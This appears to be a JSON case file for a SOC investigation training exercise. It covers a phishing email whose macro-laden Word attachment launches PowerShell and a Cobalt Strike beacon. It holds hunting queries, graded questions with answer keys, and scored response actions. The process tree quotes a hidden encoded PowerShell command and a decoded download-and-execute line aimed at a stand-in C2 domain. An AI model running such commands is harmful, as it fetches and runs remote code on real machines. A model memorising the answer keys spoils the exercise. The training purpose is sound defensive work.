@@ -1,0 +1,285 @@
+{
+  "id": "case2",
+  "title": "Case 2: Phishing Email and Malicious Attachment",
+  "difficulty": "Intermediate",
+  "category": "Email Security and Endpoint Detection",
+  "points": 150,
+  "estimatedTime": "30-40 mins",
+  "scenario": "Employee 'm.ross' in Finance received an urgent email with a macro-enabled Word document attached ('Invoice_Sept2026_Q3.docm'). Upon opening, Microsoft Word spawned a hidden PowerShell process that reached out to a newly registered malicious staging domain and injected a Cobalt Strike beacon into rundll32.exe.",
+  "learningObjectives": [
+    "Analyze email header authentication mechanisms including SPF, DKIM, and DMARC alignment",
+    "Inspect malicious attachment metadata, macros, and file hashes (SHA-256)",
+    "Reconstruct endpoint process trees to identify parent-child anomalies (e.g. Word launching PowerShell)",
+    "Trace DNS resolution and C2 network beaconing initiated by script interpreters",
+    "Perform host isolation and network egress blocking to stop active command and control sessions"
+  ],
+  "backgroundConcepts": {
+    "spfDkimDmarc": "SPF checks if the sending IP is authorized. DKIM cryptographically validates the message was not altered. DMARC ties SPF and DKIM together to enforce domain policies.",
+    "macroExecution": "Threat actors use VBA macros inside .docm or .xlsm files to execute shell commands like PowerShell or cmd upon document open.",
+    "processTreeAnalysis": "Legitimate office documents do not spawn powershell.exe, cmd.exe, or wscript.exe. This parent-child relationship is a high-fidelity indicator of compromise (IOC)."
+  },
+  "mitreMapping": [
+    {
+      "tactic": "Initial Access",
+      "techniqueId": "T1566.001",
+      "techniqueName": "Phishing: Spearphishing Attachment",
+      "relevance": "Delivery of Invoice_Sept2026_Q3.docm via email gateway.",
+      "url": "https://attack.mitre.org/techniques/T1566/001/"
+    },
+    {
+      "tactic": "Execution",
+      "techniqueId": "T1204.002",
+      "techniqueName": "User Execution: Malicious File",
+      "relevance": "User opened the attachment, allowing VBA macro code to execute.",
+      "url": "https://attack.mitre.org/techniques/T1204/002/"
+    },
+    {
+      "tactic": "Execution",
+      "techniqueId": "T1059.001",
+      "techniqueName": "Command and Scripting Interpreter: PowerShell",
+      "relevance": "WINWORD.EXE executed encoded PowerShell to download stage 2.",
+      "url": "https://attack.mitre.org/techniques/T1059/001/"
+    },
+    {
+      "tactic": "Defense Evasion",
+      "techniqueId": "T1055.001",
+      "techniqueName": "Process Injection: Dynamic-link Library Injection",
+      "relevance": "Reflective DLL injection into rundll32.exe process memory.",
+      "url": "https://attack.mitre.org/techniques/T1055/001/"
+    },
+    {
+      "tactic": "Command and Control",
+      "techniqueId": "T1071.001",
+      "techniqueName": "Application Layer Protocol: Web Protocols",
+      "relevance": "Beaconing over HTTPS to cdn-update-check.org (203.0.113.88).",
+      "url": "https://attack.mitre.org/techniques/T1071/001/"
+    }
+  ],
+  "prewrittenQueries": [
+    {
+      "name": "Suspicious Office Child Processes",
+      "query": "DeviceProcessEvents | where ParentProcessName == \"WINWORD.EXE\"",
+      "description": "Identify all processes launched directly from Microsoft Word"
+    },
+    {
+      "name": "Outbound Connections to C2 IP",
+      "query": "DeviceNetworkEvents | where DestinationIP == \"203.0.113.88\"",
+      "description": "Trace all network telemetry contacting the suspicious external C2 IP"
+    },
+    {
+      "name": "Email Authentication Failures",
+      "query": "EmailGateway | where DMARC == \"fail\"",
+      "description": "Filter incoming emails that failed DMARC policy validation"
+    }
+  ],
+  "emailDetails": {
+    "from": "Apex Billing Department <billing@urgent-invoices-corp.com>",
+    "replyTo": "collector@fake-gateway-cloud.com",
+    "returnPath": "bounce@urgent-invoices-corp.com",
+    "recipient": "m.ross@apexcorp.internal",
+    "subject": "OVERDUE INVOICE #INV-88921 - IMMEDIATE ACTION REQUIRED",
+    "received": "2026-09-27T08:10:14Z",
+    "spf": "softfail (IP 198.51.100.77 not listed in SPF record)",
+    "dkim": "none (No cryptographic signature present)",
+    "dmarc": "fail (SPF softfail + missing DKIM; p=none)",
+    "attachmentName": "Invoice_Sept2026_Q3.docm",
+    "attachmentHash": "a47f9e81b2289c83691234bcfe8172901458923a101239840239482039840293",
+    "bodySnippet": "Dear Financial Controller, your account has an outstanding balance of $48,250.00. Please view the attached invoice and enable macros to review the cryptographically verified ledger."
+  },
+  "processTree": {
+    "name": "explorer.exe (PID: 1840)",
+    "status": "normal",
+    "children": [
+      {
+        "name": "OUTLOOK.EXE (PID: 3120)",
+        "command": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\"",
+        "status": "normal"
+      },
+      {
+        "name": "WINWORD.EXE (PID: 4820)",
+        "command": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"Invoice_Sept2026_Q3.docm\"",
+        "status": "suspicious",
+        "children": [
+          {
+            "name": "powershell.exe (PID: 6104)",
+            "command": "powershell.exe -ExecutionPolicy Bypass -NoProfile -w hidden -enc SQBFAFgAIAAo...",
+            "decoded": "IEX (New-Object Net.WebClient).DownloadString('http://cdn-update-check.org/api/v1/stage')",
+            "status": "malicious",
+            "children": [
+              {
+                "name": "cmd.exe (PID: 7180)",
+                "command": "cmd.exe /c whoami & ipconfig /all",
+                "status": "malicious"
+              },
+              {
+                "name": "rundll32.exe (PID: 8290) [Cobalt Strike Beacon Injected]",
+                "command": "rundll32.exe C:\\Users\\m.ross\\AppData\\Local\\Temp\\svchost_update.tmp,DllRegisterServer",
+                "status": "critical"
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  },
+  "questions": [
+    {
+      "id": "q2_1",
+      "title": "Phishing Sender Domain",
+      "prompt": "What is the spoofed/fraudulent sender domain used in the phishing attack?",
+      "type": "text",
+      "acceptedAnswers": ["urgent-invoices-corp.com", "billing@urgent-invoices-corp.com"],
+      "points": 20,
+      "hintPenalty": 5,
+      "hints": [
+        "Check the EmailGateway table for incoming messages with high severity.",
+        "Look at the sender domain after the '@' sign."
+      ],
+      "explanation": "The email originated from 'billing@urgent-invoices-corp.com', an external domain not belonging to the company."
+    },
+    {
+      "id": "q2_2",
+      "title": "Affected Hostname",
+      "prompt": "What is the hostname of the employee workstation where the document was executed?",
+      "type": "text",
+      "acceptedAnswers": ["WKST-FIN-03"],
+      "points": 20,
+      "hintPenalty": 5,
+      "hints": [
+        "Examine the Hostname column in the DeviceProcessEvents table.",
+        "It belongs to the Finance department: WKST-FIN-..."
+      ],
+      "explanation": "Workstation 'WKST-FIN-03' was used by m.ross when the attachment was executed."
+    },
+    {
+      "id": "q2_3",
+      "title": "DMARC Authentication Result",
+      "prompt": "What was the DMARC validation outcome recorded by the email gateway?",
+      "type": "text",
+      "acceptedAnswers": ["fail"],
+      "points": 20,
+      "hintPenalty": 5,
+      "hints": [
+        "Inspect the DMARC column in the EmailGateway table.",
+        "Values can be 'pass', 'softfail', 'none', or 'fail'."
+      ],
+      "explanation": "DMARC evaluated to 'fail' because SPF soft-failed and no valid DKIM signature was present."
+    },
+    {
+      "id": "q2_4",
+      "title": "Malicious Attachment Name",
+      "prompt": "What is the exact filename of the macro-enabled document attached to the email?",
+      "type": "text",
+      "acceptedAnswers": ["Invoice_Sept2026_Q3.docm"],
+      "points": 20,
+      "hintPenalty": 5,
+      "hints": [
+        "Check the AttachmentName column in EmailGateway or DeviceFileEvents.",
+        "It has a .docm extension."
+      ],
+      "explanation": "The file 'Invoice_Sept2026_Q3.docm' contained the malicious macro code."
+    },
+    {
+      "id": "q2_5",
+      "title": "Suspicious Child Process",
+      "prompt": "What script interpreter executable was directly spawned by WINWORD.EXE?",
+      "type": "text",
+      "acceptedAnswers": ["powershell.exe", "powershell"],
+      "points": 25,
+      "hintPenalty": 5,
+      "hints": [
+        "Run the query: DeviceProcessEvents | where ParentProcessName == \"WINWORD.EXE\"",
+        "Look at the ProcessName column."
+      ],
+      "explanation": "WINWORD.EXE spawned powershell.exe with -ExecutionPolicy Bypass and encoded command line."
+    },
+    {
+      "id": "q2_6",
+      "title": "Adversary C2 Domain",
+      "prompt": "What suspicious domain was queried by DNS and contacted for Stage 2 payload retrieval?",
+      "type": "text",
+      "acceptedAnswers": ["cdn-update-check.org"],
+      "points": 25,
+      "hintPenalty": 5,
+      "hints": [
+        "Review the DnsEvents table or decoded PowerShell command line.",
+        "It ends with '.org'."
+      ],
+      "explanation": "The domain 'cdn-update-check.org' was contacted to download the stage 2 payload."
+    },
+    {
+      "id": "q2_7",
+      "title": "Adversary C2 IP Address",
+      "prompt": "What external IP address resolved from the C2 domain and received beaconing traffic?",
+      "type": "text",
+      "acceptedAnswers": ["203.0.113.88"],
+      "points": 20,
+      "hintPenalty": 5,
+      "hints": [
+        "Inspect the ResolvedIP in DnsEvents or DestinationIP in DeviceNetworkEvents.",
+        "The IP starts with 203.0."
+      ],
+      "explanation": "DNS resolved cdn-update-check.org to 203.0.113.88, which subsequently received outbound C2 beacons."
+    }
+  ],
+  "availableActions": [
+    {
+      "id": "action_isolate_endpoint",
+      "name": "Isolate Endpoint (WKST-FIN-03)",
+      "isAppropriate": true,
+      "pointsReward": 15,
+      "feedback": "Host WKST-FIN-03 isolated from the corporate network, cutting off Cobalt Strike C2 beaconing while preserving memory for triage."
+    },
+    {
+      "id": "action_block_domain",
+      "name": "Block Malicious Domain & IP",
+      "isAppropriate": true,
+      "pointsReward": 10,
+      "feedback": "Domain cdn-update-check.org sinkholed on internal DNS and IP 203.0.113.88 blocked on perimeter firewall."
+    },
+    {
+      "id": "action_quarantine_email",
+      "name": "Purge & Quarantine Phishing Email",
+      "isAppropriate": true,
+      "pointsReward": 10,
+      "feedback": "Purged Invoice_Sept2026_Q3.docm from all user mailboxes across Microsoft 365."
+    },
+    {
+      "id": "action_reboot_host",
+      "name": "Immediately Reboot Workstation",
+      "isAppropriate": false,
+      "pointsPenalty": 15,
+      "feedback": "Error: Rebooting wipes volatile RAM, destroying the Cobalt Strike beacon and memory injection artifacts before memory dumps can be acquired."
+    },
+    {
+      "id": "action_close_unresolved",
+      "name": "Close Incident",
+      "isAppropriate": false,
+      "pointsPenalty": 25,
+      "feedback": "Severe Error: The system has an active in-memory C2 agent. Closing the ticket leaves an active backdoor in the network."
+    }
+  ],
+  "requiredActions": ["action_isolate_endpoint", "action_block_domain", "action_quarantine_email"],
+  "postInvestigationExplanation": {
+    "summary": "This attack followed classic initial access via spearphishing attachment (T1566.001). The malicious Word document executed an obfuscated macro that launched PowerShell to pull down a second-stage payload and injected a beacon into rundll32.exe. Prompt host isolation and C2 sinkholing prevented data exfiltration or domain escalation.",
+    "keyTakeaways": [
+      "VBA macro execution from internet-downloaded Office documents should be blocked via Group Policy / Attack Surface Reduction (ASR) rules.",
+      "EDR process lineage rules (Word $\\rightarrow$ PowerShell) provide immediate high-confidence alerts.",
+      "Do not reboot compromised hosts before memory preservation, as volatile evidence in RAM is lost."
+    ]
+  },
+  "interviewQuestions": [
+    {
+      "question": "Why is Word spawning PowerShell considered an immediate indicator of compromise?",
+      "answer": "Microsoft Word is a document editor. Legitimate office workflows do not require Word to execute scripting interpreters like PowerShell or cmd. This behavior almost exclusively indicates malicious macro execution."
+    },
+    {
+      "question": "What is the difference between SPF, DKIM, and DMARC?",
+      "answer": "SPF specifies which IP addresses are authorized to send mail for a domain. DKIM attaches a cryptographic signature to verify message integrity. DMARC instructs receiving mail servers on how to handle messages that fail SPF and DKIM (none, quarantine, reject)."
+    },
+    {
+      "question": "Why should a SOC analyst isolate an endpoint instead of shutting it down?",
+      "answer": "Isolating network interfaces severs attacker command-and-control while keeping the machine powered on, allowing forensic collection of volatile RAM, unencrypted payloads, and active process states."
+    }
+  ]
+}
